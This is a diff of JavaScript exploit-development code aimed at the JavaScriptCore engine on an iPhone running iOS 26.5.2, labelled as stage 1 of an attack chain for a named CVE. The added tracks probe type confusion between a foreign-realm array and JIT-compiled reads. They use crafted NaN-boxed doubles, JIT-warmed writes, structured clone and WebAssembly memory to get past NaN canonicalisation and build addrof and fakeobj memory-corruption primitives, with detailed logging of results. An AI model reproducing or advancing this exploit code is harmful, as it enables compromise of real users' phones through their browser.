+// TRACK D: DataView getBigUint64 as purifyNaN bypass
+// DataView.getBigUint64 returns BigInt — no float, no purifyNaN
+// If we can get a DataView over an ArrayBuffer that shares memory
+// with the confused array's butterfly slot[0], we win.
+//
+// New idea: transfer the confused array's data via structured clone
+// (postMessage to self) — does the clone preserve the JSValue bits?
 // ============================================================
-async function test_wasm_read() {
-  L.info('=== T6: WASM integer channel ===');
+async function track_D_dataview_clone() {
+  L.info('=== TRACK D: DataView + structured clone tricks ===');
 
+  const victim = { _D_: 0xDDDD };
+  const foreign = iframeRealm._mkmix(victim);
+  const confused = do_spread_arr(foreign);
+
+  // Test: does structuredClone preserve confused array's slot[0]?
+  // structuredClone deep-copies — during copy it reads each element
+  // The read happens via... what path? If it uses GetByVal it'll see the object.
+  try {
+    const cloned = structuredClone(confused);
+    L.info(`cloned[0] type: ${typeof cloned[0]}`);
+    rawCopy(cloned, _rc_buf, 0);
+    L.info(`cloned[0] via JIT: ${hex(f2i(_rc_buf[0]))}`);
+  } catch(e) {
+    L.info(`structuredClone threw: ${e.message}`);
+  }
+
+  // Test: Array.from on confused array
+  const from_arr = Array.from(confused);
+  L.info(`Array.from(confused)[0] type: ${typeof from_arr[0]}`);
+  rawCopy(from_arr, _rc_buf, 0);
+  L.info(`Array.from confused[0] via JIT: ${hex(f2i(_rc_buf[0]))}`);
+
+  // Test: spread into new local array via different operator
+  const spread_copy = [...confused];
+  L.info(`[...confused][0] type: ${typeof spread_copy[0]}`);
+  rawCopy(spread_copy, _rc_buf, 0);
+  L.info(`[...confused][0] via JIT: ${hex(f2i(_rc_buf[0]))}`);
+
+  // Test: JSON.stringify to intercept value
+  // If JSON.stringify hits confused[0] as an object, it calls toJSON/valueOf
+  try {
+    const json = JSON.stringify(confused);
+    L.info(`JSON.stringify(confused): ${json.slice(0, 80)}`);
+  } catch(e) {
+    L.info(`JSON.stringify threw: ${e.message}`);
+  }
+
+  // Test: Float64Array.from on confused
+  try {
+    const f64_from = new Float64Array(confused);
+    const big_from = new BigUint64Array(f64_from.buffer);
+    L.info(`Float64Array(confused)[0] = ${f64_from[0]}`);
+    L.info(`BigUint64 of that: ${hex(big_from[0])}`);
+    if ((big_from[0] >> 48n) === 0xffffn) {
+      L.crit(`Float64Array(confused) BigUint64[0] = ${hex(big_from[0])} ← JSValue PTR!`);
+    }
+  } catch(e) {
+    L.info(`Float64Array(confused) threw: ${e.message}`);
+  }
+
+  // Key test: use confused array as source for WASM memory.set
+  // WASM memory.copy from a JS array goes through a different path
   const wasm_bytes = new Uint8Array([
     0x00,0x61,0x73,0x6d, 0x01,0x00,0x00,0x00,
     0x01, 0x10, 0x03,
@@ -555,28 +445,151 @@ async function test_wasm_read() {
       0x09, 0x00, 0x20,0x00, 0x20,0x01, 0x37,0x03,0x00, 0x0b,
       0x09, 0x00, 0x20,0x00, 0x20,0x01, 0x39,0x03,0x00, 0x0b,
   ]);
-
-  let inst;
   try {
-    inst = await WebAssembly.instantiate(wasm_bytes);
-    L.ok('WASM instantiated');
+    const inst = await WebAssembly.instantiate(wasm_bytes);
+    const { mem, write_i64 } = inst.exports;
+    const wasm_big = new BigUint64Array(mem.buffer);
+
+    // Try: set WASM memory from confused array values
+    // This calls ToNumber on each element...
+    const wasm_u8 = new Uint8Array(mem.buffer);
+    // Write confused[0] via the write_i64 path
+    // We need to get the raw bits somehow first
+    // Write a probe: write_i64(0, confused[0])
+    // If confused[0] is treated as BigInt... it's not, it's object
+    // But let's see what happens
+
+    // Alternative: use WASM memory as a DataView target
+    // Write doubles directly
+    for (let i = 0; i < 8; i++) {
+      const v = confused[i];
+      if (typeof v === 'number') {
+        // Write via DataView with known LE
+        const dv = new DataView(mem.buffer);
+        dv.setFloat64(i * 8, v, true);
+      }
+    }
+    L.info('WASM mem after writing confused numbers:');
+    for (let i = 0; i < 8; i++) {
+      const b = wasm_big[i];
+      const t16 = b >> 48n;
+      L.info(`  wasm_big[${i}]: ${hex(b)}${t16 === 0xffffn ? ' ← PTR!' : ''}`);
+    }
+
   } catch(e) {
-    L.err(`WASM fail: ${e.message}`);
-    return;
+    L.info(`WASM track: ${e.message}`);
+  }
+}
+
+// ============================================================
+// TRACK E: valueOf interception + BigInt conversion trick
+// Key insight: if confused[0] is an object (via interpreter),
+// then confused[0].valueOf() is callable. If we PUT a specially
+// crafted valueOf on the victim that returns a BigInt encoding
+// of its own address... except we don't know the address yet.
+//
+// Different angle: use the type confusion in REVERSE.
+// Instead of reading the pointer OUT of confused[0],
+// WRITE a known JSValue INTO a double array slot,
+// then READ it back via the interpreter to get a "fake object".
+//
+// This is the FAKEOBJ direction:
+// Write i2f(0xFFFF_000012345678n) into a local double array slot[0]
+// Read that slot via interpreter → JSC dereferences 0x12345678 as JSObject*
+// This will crash (invalid ptr) but tells us the write path is clean.
+//
+// Better: First use addrof to get a REAL valid pointer, then fakeobj it back.
+// Since addrof is blocked, let's try to get a real ptr via a different channel.
+//
+// CHANNEL: JSC's WeakRef + FinalizationRegistry
+// WeakRef holds an object without preventing GC.
+// FinalizationRegistry callback fires after GC with a held value.
+// Neither gives us the raw address.
+//
+// CHANNEL: postMessage timing attack
+// Cross-realm postMessage transfers ArrayBuffers.
+// A detached ArrayBuffer's backing ptr might be leaked via error messages?
+// Unlikely but worth a quick probe.
+//
+// REAL APPROACH: Use confused array as a WRITE primitive to corrupt
+// another object's internal state, without needing the address.
+// If confused[0] = X (object) via interpreter, and
+// confused[0] = val (double write) via JIT storeDouble...
+// The storeDouble writes the raw IEEE754 bits into butterfly[0].
+// If those bits happen to look like a valid JSValue for another type...
+// ============================================================
+async function track_E_write_primitive() {
+  L.info('=== TRACK E: Write primitive via JIT storeDouble ===');
+
+  // The key: JIT storeDouble path writes raw IEEE754 bits to butterfly
+  // WITHOUT purifyNaN on the WRITE side (purifyNaN only on READ)
+  // So if we write i2f(0xFFFF_ptr) into an ArrayWithDouble slot via JIT,
+  // the butterfly contains the raw 0xFFFF_ptr bits.
+  // Then reading via interpreter → JSC sees JSValue 0xFFFF_ptr → object!
+
+  // TEST: Can we write a crafted double that looks like a JSValue?
+  const craft_bits = 0xffff000012345678n;
+  const craft_double = i2f(craft_bits);
+  L.info(`Crafted double: i2f(0xffff000012345678n) = ${craft_double} (NaN: ${isNaN(craft_double)})`);
+
+  // Write via local ArrayWithDouble JIT path
+  const local_dbl = [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
+
+  // Warm a write function so JIT compiles it as storeDouble on ArrayWithDouble
+  function write_slot0(arr, val) { arr[0] = val; }
+  for (let i = 0; i < 100000; i++) write_slot0(local_dbl, i * 0.001);
+  L.ok('write_slot0 warmed as storeDouble on ArrayWithDouble');
+
+  // Now write the crafted double
+  write_slot0(local_dbl, craft_double);
+
+  // Read back via JIT rawCopy
+  rawCopy(local_dbl, _rc_buf, 0);
+  const jit_read = f2i(_rc_buf[0]);
+  L.info(`JIT rawCopy after write: ${hex(jit_read)}`);
+
+  // Read back via interpreter
+  const interp_read = local_dbl[0];
+  L.info(`Interpreter read after write: type=${typeof interp_read} val=${interp_read}`);
+
+  // The critical check: did the write preserve the bits?
+  if (jit_read === craft_bits) {
+    L.crit('JIT write preserved raw bits! storeDouble path is CLEAN');
+    L.crit('If interpreter reads as object: FAKEOBJ WORKS (needs valid ptr though)');
+  } else if (jit_read === 0x7ff8000000000000n) {
+    L.warn('JIT write canonicalized NaN on WRITE path too');
+    L.warn('purifyNaN fires on storeDouble write as well — both paths blocked');
+  } else {
+    L.warn(`JIT write: ${hex(jit_read)} (unexpected)`);
   }
 
-  const { mem } = inst.exports;
-  const wasm_big = new BigUint64Array(mem.buffer);
+  // Check if interpreter sees an object
+  if (typeof interp_read === 'object') {
+    L.crit('Interpreter sees OBJECT from crafted double! FAKEOBJ path confirmed!');
+    L.crit('With a valid heap pointer, we can create fake objects!');
+  }
 
-  // Confirm BigUint64 on WASM memory bypasses purifyNaN
-  wasm_big[0] = 0xffff000012345678n;
-  L.ok(`WASM BigUint64 preserved: ${hex(wasm_big[0])}`);
+  // Also test on the CONFUSED array
+  // Write a crafted value into confused[0] via JIT
+  // Then read confused[0] via interpreter
+  L.info('--- Testing write then read on confused array ---');
+  const victim = { _E_: 0xEEEE };
+  const foreign = iframeRealm._mkmix(victim);
+  const confused = do_spread_arr(foreign);
 
-  // Key test: use write_i64 to store a known JSValue bit pattern
-  // then read it back — confirming BigInt is the clean integer channel
-  const { write_i64 } = inst.exports;
-  write_i64(0, 0xffff000012345678n);
-  L.ok(`write_i64 preserved: ${hex(wasm_big[0])}`);
+  // First confirm confused[0] via interpreter = victim
+  L.info(`confused[0] === victim before write: ${confused[0] === victim}`);
+
+  // Write a double into confused[0] via JIT write path
+  write_slot0(confused, craft_double);
+
+  // Now read confused[0] via interpreter — what do we get?
+  const after_write = confused[0];
+  L.info(`confused[0] via interpreter AFTER write: type=${typeof after_write}`);
+  rawCopy(confused, _rc_buf, 0);
+  L.info(`confused[0] via JIT AFTER write: ${hex(f2i(_rc_buf[0]))}`);
+
+  // The goal: write a valid ptr, read as object = fakeobj
 }
 
 // ============================================================
@@ -584,47 +597,36 @@ async function test_wasm_read() {
 // ============================================================
 async function main() {
   L.crit('=== CHAIN B: iOS 26.5.2 / iPhone 15 / A16 / arm64e ===');
-  L.info('Stage 1: CVE-2026-112659 — v12');
-  L.info('KEY: Finding which method produces true ArrayWithDouble in foreign realm');
+  L.info('Stage 1: CVE-2026-112659 — v13: 5-track purifyNaN bypass');
+  L.info('TYPE CONFUSION CONFIRMED. Need raw JSValue read path.');
   L.info('='.repeat(60));
 
   await init();
+  await jit_warmup();
 
-  // T1: Find ArrayWithDouble method
-  const foreign_pure = await test_find_arraywithDouble();
   L.info('');
-
-  // T2: JIT warmup
-  await jit_warmup(foreign_pure);
+  const A = await track_A_atomics();
   L.info('');
-
-  // T3: ADDROF attempt
-  const addrof = await test_addrof(foreign_pure);
+  await track_B_int32_spec();
   L.info('');
-
-  // T4: BigUint64 spray
-  await test_bigu64_spray();
+  await track_C_oob_read();
   L.info('');
-
-  // T5: TypedArray view tricks
-  await test_typed_array_view();
+  await track_D_dataview_clone();
   L.info('');
-
-  // T6: WASM channel
-  await test_wasm_read();
+  await track_E_write_primitive();
 
   L.info('');
   L.info('='.repeat(60));
-  L.crit('v12 RESULTS — copy full log, report ALL:');
-  L.info('T1: Which method (A/B/C/D/E) shows SLOW assign-cycle?');
-  L.info('    Each method assign-cycle time (ms)');
-  L.info('T2: Warmup completed?');
-  L.info('T3: Strategy 1/2/3 — JIT hex value for slot[0]');
-  L.info('    Is it 0x7ff8... or 0xffff...?');
-  L.info('    All 8 slots via JIT + interpreter');
-  L.info('T4: Any size that showed JSValue patterns in BigUint64 spray?');
-  L.info('T5: slot[0] via BigUint64 shared buffer?');
-  L.info('T6: WASM BigUint64 preserved?');
+  L.crit('v13 RESULTS — copy FULL log, report ALL:');
+  L.info('Track A: Atomics test write/readback hex. Any JSValue PTRs in SAB scan?');
+  L.info('Track B: confused[0]|0 value. confused[0]+0 value. valueOf fired? (true/false)');
+  L.info('Track C: Any slot OOB showing 0xFFFF... pattern?');
+  L.info('         Float64Array(confused)[0] = ? BigUint64 of that = ?');
+  L.info('Track D: Array.from(confused)[0] type + JIT bits.');
+  L.info('         Float64Array(confused) BigUint64[0] hex value.');
+  L.info('Track E: JIT rawCopy after crafted write: hex value.');
+  L.info('         Interpreter read after crafted write: type (number/object/NaN).');
+  L.info('         confused[0] after write: JIT hex + interp type.');
   L.info('='.repeat(60));
 }
 
